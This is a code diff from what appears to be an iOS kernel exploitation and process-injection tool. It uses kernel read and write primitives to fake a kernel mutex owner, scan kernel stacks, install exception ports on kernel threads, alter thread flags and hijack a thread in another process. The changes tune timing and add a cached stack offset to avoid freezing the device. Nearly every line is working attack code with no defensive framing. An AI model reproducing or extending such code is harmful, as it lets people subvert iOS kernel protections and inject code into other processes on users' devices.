@@ -250,7 +250,7 @@ typedef struct { mach_port_t port; uint32_t mask, behavior; kern_return_t kr; vo
 static void *swap_helper(void *p) { swap_arg *a = p; while (!a->go) usleep(1000);
     if (a->go > 0) a->kr = thread_set_exception_ports(g_dport, a->mask, a->port, a->behavior, ARM_THREAD_STATE64); a->done = 1; return NULL; }
 // installs (port, behavior) for the exceptions in `mask` on the kernel thread whose thread_ro is tro
-static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t behavior) {
+static int swap_ports_held(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t behavior) {
     dmutex m; uint64_t D_tro = k64(g_D + O->i_th_tro); if (dm_read(&m)) return -1;
     CHECK(m.lo == 0 && m.tsid == 0, "dummy mutex busy (%x %x)", m.lo, m.tsid);
     // While the dummy's mutex is held by the fake owner, anything that takes this task's lock and then a thread's
@@ -261,8 +261,10 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     uint64_t H = own_thread(t, NULL);        // (its kernel stack exists only while it sits in the call: read later)
     if (!H) { a.go = -1; L(@"[INJ] helper kernel thread not found"); return -1; }
     if (dm_set(g_Octid, 0)) { a.go = -1; return -1; }
+    // (A kernel read opens a file, and that takes the task lock. It froze a whole iPhone twice on 31 Dec 2026, when
+    // powerexceptionsd asked for this app's CPU time in that moment: see swap_ports, and keep this time short.)
     a.go = 1; double t0 = CFAbsoluteTimeGetCurrent(); int blocked = 0;
-    while (CFAbsoluteTimeGetCurrent() - t0 < 8 && !a.done) { if (dm_read(&m)) break; if (m.lo == (g_Octid | 0x40000000u) && m.tsid) { blocked = 1; break; } usleep(50000); }
+    while (CFAbsoluteTimeGetCurrent() - t0 < 8 && !a.done) { if (dm_read(&m)) break; if (m.lo == (g_Octid | 0x40000000u) && m.tsid) { blocked = 1; break; } usleep(3000); }
     if (!blocked) {     // undo the fake lock if the helper is not waiting on it
         L(@"[INJ] helper did not block (done %d kr 0x%x state %x)", a.done, a.kr, m.lo); if (a.done && m.lo == g_Octid) dm_set(0, 0); return -1; }
     // from here on the helper sleeps on the fake lock: whatever happens, the release below must run
@@ -273,7 +275,8 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     // The frame: the dummy's thread_ro, the mask two words on, the dummy thread and the helper thread at +7 and +8.
     // On most kernels the helper thread also stands three words before it; 27.0.1 on A16 keeps something else there,
     // so that word decides only when the four others match in more than one place.
-    int lowest = 0x4000;
+    int lowest = 0x4000; static int seen; if (!seen) { NSInteger v = [NSUserDefaults.standardUserDefaults integerForKey:@"swapDepth"]; if (v >= 0x18 && v <= 0x4000 - 0x48 && !(v & 7)) seen = (int)v; }       // the same call sleeps at the same depth: where the last one was found is read first
+    if (!e && seen && !kr(ks + seen - 0x18, pg + seen - 0x18, 0x60)) { uint64_t *q = (uint64_t *)(pg + seen); if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H && q[-3] == H) slot = ks + seen; }
     for (int at = 0x4000 - 0x200; !e && at >= 0 && !slot; at -= 0x200) { if (kr(ks + at, pg + at, 0x200)) break; lowest = at;
         for (int o = lowest + 0x18; o + 0x48 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o);
             if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H && q[-3] == H) slot = ks + o; } }
@@ -290,6 +293,8 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     // release: owner 0 + NEEDS_WAKEUP, then a real lock/unlock by this thread (the registered inheritor) wakes the helper
     if (dm_set(0x40000000u, tsid)) { L(@"[INJ] could not release the dummy mutex - helper stays blocked"); return -1; }
     kern_return_t k = thread_set_exception_ports(g_dport, 0, port, behavior, ARM_THREAD_STATE64);
+    L(@"[INJ] the lock was held for %.2f s", CFAbsoluteTimeGetCurrent() - t0);
+    if (slot && seen != (int)(slot - ks)) { seen = (int)(slot - ks); [NSUserDefaults.standardUserDefaults setInteger:seen forKey:@"swapDepth"]; }
     for (int i = 0; i < 100 && !a.done; i++) usleep(50000);
     CHECK(k == KERN_SUCCESS && a.done && a.kr == KERN_SUCCESS, "swap call results %d / done %d kr 0x%x", k, a.done, a.kr);
     if (dm_read(&m) || m.lo || m.tsid) L(@"[INJ] warning: dummy mutex left as %x / %x", m.lo, m.tsid);
@@ -298,6 +303,23 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     for (int i = 1; i < 14; i++) if (mask & (1u << i)) { uint8_t ent[0x18]; if (kr(act + 32ull * i, ent, 0x18)) return -1;
         CHECK(*(uint64_t *)ent && *(uint32_t *)(ent + 12) == behavior, "action %d not installed", i); }
     return 0;
+}
+
+// The kernel's sum of a task's CPU time (proc_pid_rusage) holds the task lock and takes the mutex of every thread but
+// those with TH_OPT_IDLE_THREAD. The dummy, which sleeps for ever, carries that option while its mutex is held.
+#define OPT_IDLE 0x80ull
+extern int proc_pid_rusage(int pid, int flavor, void *buffer);
+static volatile int g_ask, g_asked;       // test ("asklock"): this app asks for its own CPU time all the time, as powerexceptionsd may
+static void *asker(void *p) { static uint8_t b[0x400]; while (g_ask) { if (!proc_pid_rusage(getpid(), 4, b)) g_asked++; usleep(500); } return NULL; }
+static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t behavior) {
+    uint64_t A = g_D + O->i_th_options, v = 0, w = 0; if (kr(A, &v, 8)) return -1; CHECK(!(v & OPT_IDLE), "dummy thread options 0x%llx", v);
+    if (kw("dummy options", A, v | OPT_IDLE)) return -1;
+    if (kr(A, &w, 8) || w != (v | OPT_IDLE)) { L(@"[INJ] dummy thread options read back as 0x%llx, 0x%llx expected", w, v | OPT_IDLE); if (!((w ^ v) & ~OPT_IDLE)) kw("dummy options", A, v); return -1; }
+    pthread_t q; int ask = [NSProcessInfo.processInfo.arguments containsObject:@"asklock"]; if (ask) { g_asked = 0; g_ask = 1; pthread_create(&q, NULL, asker, NULL); }
+    int e = swap_ports_held(tro, mask, port, behavior);
+    if (ask) { g_ask = 0; pthread_join(q, NULL); L(@"[INJ] asked for the CPU time %d times meanwhile", g_asked); }
+    dmutex m; if (!dm_read(&m) && !m.lo && !m.tsid) { if (!kr(A, &w, 8) && (w & OPT_IDLE)) kw("dummy options", A, w & ~OPT_IDLE); }       // (still held after a failure: the option stays)
+    return e;
 }
 
 // ---------------- the bootstrap ----------------
@@ -596,7 +618,10 @@ static int bootstrap_main(void) {
     // mutex). The qword there is {three bytes, active bits, AST word}: setting a bit of the AST word raises its value,
     // so it goes in with one atomic store while the thread may be running.
     { uint64_t M = X + O->i_th_mutex, E = X + O->i_th_excinfo, lo = E - 0x20; static const uint8_t z[24];
-      if (kr(lo, w, WIN)) return -1; const uint8_t *m = w + (M - lo);
+      // Only the two ranges that are checked are read: the exception info (24 bytes) and the AST word / mutex (16 bytes).
+      memset(w, 0, WIN);
+      if (kr(E, w + 0x20, 0x18) || kr(M - 8, w + (M - 8 - lo), 16)) return -1;
+      const uint8_t *m = w + (M - lo);
       CHECK(!memcmp(w + 0x20, z, 24) && !(*(uint32_t *)(m - 4) & ~apc) && !*(uint32_t *)(m + 4), "thread changed meanwhile");
       if (kw("exception info", E, 23) || kw("exception code", E + 8, 0xE000000000dbba00ull)) return -1;
       uint64_t a8[2]; if (kr(M - 8, a8, 16)) return -1;
@@ -631,7 +656,7 @@ static int bootstrap_main(void) {
         if (pump_local_create(&g_pumpA, "/private/var/tmp/rl", "main")) break;
         }
         g_slowerr = 0; if (pump_build(&g_pumpA, slow_caller, NULL, A, pump_sym("_dispatch_main_q")) || g_slowerr) break;
-        if (!g_target) { uint64_t pid2 = pump_call(&g_pumpA, pump_fn("getpid"), 0); if (pid2 != g_inj_sbpid) { L(@"[INJ] pump A test: %llu", pid2); break; } }       // target mode: the borrowed thread may be the main thread - the channel is tried after it got its state back
+        if (!g_target) { uint64_t pid2 = pump_call_timeout(&g_pumpA, 30000, pump_fn("getpid"), 0); if (pid2 != g_inj_sbpid) { L(@"[INJ] pump A test: %llu", pid2); break; } }       // target mode: the borrowed thread may be the main thread - the channel is tried after it got its state back
         rc = 0;
     } while (0);
     int rr = slow_restore(); STEP("pump on the main queue %s (%d slow calls); borrowed thread %s", rc ? "FAILED" : "works", g_slow, rr ? "NOT restored" : "restored");
